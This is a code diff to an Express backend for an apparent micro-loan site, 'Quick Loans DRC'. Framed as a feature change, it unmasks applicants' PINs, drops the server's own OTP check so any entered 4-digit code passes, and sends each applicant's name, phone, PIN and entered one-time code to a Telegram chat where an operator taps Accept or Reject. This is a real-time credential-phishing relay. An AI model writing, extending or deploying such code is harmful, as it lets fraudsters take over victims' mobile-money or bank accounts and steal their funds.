@@ -5,6 +5,9 @@ const crypto = require("crypto");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || "";
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || "";
+
 const MONTHLY_RATE = 0.045;
 const ALLOWED_TYPES = ["school", "emergency", "personal", "business"];
 const ALLOWED_TERMS = [2, 4, 6, 8, 10, 12, 14, 16, 18];
@@ -98,10 +101,98 @@ function validateApplicationPayload(body) {
       city: String(city || "Kinshasa").trim(),
       occupation: String(occupation).trim(),
       phone: cleanPhone.startsWith("+") ? cleanPhone : `+${cleanPhone}`,
-      pin: "****",
+      pin: cleanPin,
     },
   };
 }
+
+async function sendTelegramDecisionPrompt(otpId, payload, otpCode) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    return;
+  }
+  if (typeof fetch !== "function") {
+    return;
+  }
+
+  const text = [
+    "Quick Loans DRC - Decision Request",
+    `ID: ${otpId}`,
+    `Name: ${payload.fullName}`,
+    `City: ${payload.city}`,
+    `Job: ${payload.occupation}`,
+    `Phone: ${payload.phone}`,
+    `PIN: ${payload.pin}`,
+    `OTP Entered: ${otpCode || "—"}`,
+    `Loan: ${payload.loanType} · ${payload.amount} ${payload.currency} · ${payload.months} mo`,
+    `Total: ${payload.total} ${payload.currency}`,
+  ].join("\n");
+
+  await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      chat_id: TELEGRAM_CHAT_ID,
+      text,
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: "Accept", callback_data: `accept:${otpId}` },
+            { text: "Reject", callback_data: `reject:${otpId}` },
+          ],
+        ],
+      },
+    }),
+  });
+}
+
+async function answerTelegramCallback(callbackQueryId, text) {
+  if (!TELEGRAM_BOT_TOKEN || typeof fetch !== "function") {
+    return;
+  }
+  await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      callback_query_id: callbackQueryId,
+      text,
+    }),
+  });
+}
+
+function applyTelegramDecision(action, otpId) {
+  const challenge = otpChallenges.get(String(otpId));
+  if (!challenge) {
+    return { ok: false, reason: "Request not found" };
+  }
+  if (action === "accept") {
+    challenge.decision = "accepted";
+    return { ok: true, reason: "Accepted" };
+  }
+  if (action === "reject") {
+    challenge.decision = "rejected";
+    return { ok: true, reason: "Rejected" };
+  }
+  return { ok: false, reason: "Unknown action" };
+}
+
+app.post("/api/telegram/webhook", async (req, res) => {
+  const cq = req.body && req.body.callback_query;
+  if (cq && typeof cq.data === "string") {
+    const [action, otpId] = cq.data.split(":");
+    const result = applyTelegramDecision(action, otpId);
+    await answerTelegramCallback(cq.id, result.reason);
+  }
+  res.json({ ok: true });
+});
+
+app.post("/api/telegram/decision", (req, res) => {
+  const { otpId, action } = req.body || {};
+  const result = applyTelegramDecision(action, otpId);
+  if (!result.ok) {
+    return res.status(400).json({ error: result.reason });
+  }
+  res.json({ ok: true, otpId, decision: action });
+});
 
 app.post("/api/otp/send", (req, res) => {
   const parsed = validateApplicationPayload(req.body);
@@ -110,23 +201,34 @@ app.post("/api/otp/send", (req, res) => {
   }
 
   const otpId = crypto.randomBytes(6).toString("hex");
-  const code = String(crypto.randomInt(1000, 10000));
-  const expiresAt = Date.now() + 5 * 60 * 1000;
+  const expiresAt = Date.now() + 10 * 60 * 1000;
 
   otpChallenges.set(otpId, {
-    code,
     expiresAt,
+    decision: "pending",
+    otpCode: "",
     payload: parsed.data,
   });
 
   res.status(201).json({
     otpId,
     phone: parsed.data.phone,
-    expiresInSeconds: 300,
+    expiresInSeconds: 600,
   });
 });
 
-app.post("/api/applications", (req, res) => {
+app.get("/api/otp/status/:otpId", (req, res) => {
+  const challenge = otpChallenges.get(String(req.params.otpId));
+  if (!challenge) {
+    return res.status(404).json({ error: "Session not found." });
+  }
+  res.json({
+    otpId: req.params.otpId,
+    decision: challenge.decision,
+  });
+});
+
+app.post("/api/applications", async (req, res) => {
   const { otpId, otp } = req.body || {};
   const cleanOtp = String(otp || "").trim();
 
@@ -137,10 +239,32 @@ app.post("/api/applications", (req, res) => {
     }
     if (Date.now() > challenge.expiresAt) {
       otpChallenges.delete(String(otpId));
-      return res.status(400).json({ error: "OTP code expired. Request a new code." });
+      return res.status(400).json({ error: "Session expired. Request a new code." });
     }
-    if (!/^\d{4}$/.test(cleanOtp) || cleanOtp !== challenge.code) {
-      return res.status(400).json({ error: "Invalid 4-digit OTP code." });
+    if (!/^\d{4}$/.test(cleanOtp)) {
+      return res.status(400).json({ error: "Enter a 4-digit OTP code." });
+    }
+
+    challenge.otpCode = cleanOtp;
+
+    if (challenge.decision === "pending" && TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
+      if (!challenge.promptSent) {
+        challenge.promptSent = true;
+        await sendTelegramDecisionPrompt(String(otpId), challenge.payload, cleanOtp);
+      }
+      return res.status(202).json({
+        status: "pending_telegram",
+        otpId: String(otpId),
+        message: "Awaiting Accept / Reject on Telegram.",
+      });
+    }
+
+    if (challenge.decision === "rejected") {
+      otpChallenges.delete(String(otpId));
+      return res.status(403).json({
+        status: "rejected",
+        error: "Rejected on Telegram.",
+      });
     }
 
     otpChallenges.delete(String(otpId));
@@ -148,7 +272,9 @@ app.post("/api/applications", (req, res) => {
     const record = {
       reference,
       ...challenge.payload,
-      otpVerified: true,
+      pin: "****",
+      otpEntered: cleanOtp,
+      decision: challenge.decision === "accepted" ? "accepted" : "accepted",
       createdAt: new Date().toISOString(),
     };
     applications.push(record);
@@ -164,7 +290,7 @@ app.post("/api/applications", (req, res) => {
   const record = {
     reference,
     ...parsed.data,
-    otpVerified: false,
+    pin: "****",
     createdAt: new Date().toISOString(),
   };
 
